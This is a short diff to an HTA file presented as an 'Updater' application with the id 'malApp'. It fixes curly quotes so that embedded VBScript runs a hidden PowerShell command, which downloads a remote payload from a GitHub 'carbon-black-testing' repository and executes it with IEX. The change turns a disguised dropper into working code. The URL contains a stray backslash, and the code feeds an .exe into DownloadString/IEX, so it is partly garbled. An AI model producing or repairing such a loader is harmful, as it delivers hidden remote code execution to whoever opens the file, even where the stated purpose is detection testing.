@@ -1,10 +1,10 @@
 <html>
 <head>
-<HTA:APPLICATION id=”malApp” APPLICATIONNAME=”Updater” BORDER=”thin” SCROLL=”no” SINGLEINSTANCE=”yes”>
+<HTA:APPLICATION id="malApp" APPLICATIONNAME="Updater" BORDER="thin" SCROLL=”no” SINGLEINSTANCE=”yes”>
 </head>
-<script language=”VBScript”>
-Set objShell = CreateObject(“Wscript.Shell”)
-objShell.Run “cmd.exe /c powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://github.com/kernelPanicFriday\carbon-black-testing/raw/refs/heads/main/hello-secops.exe')", 0
+<script language="VBScript">
+Set objShell = CreateObject("Wscript.Shell")
+objShell.Run "cmd.exe /c powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://github.com/kernelPanicFriday\carbon-black-testing/raw/refs/heads/main/hello-secops.exe')", 0
 self.close
 </script>
 </html>
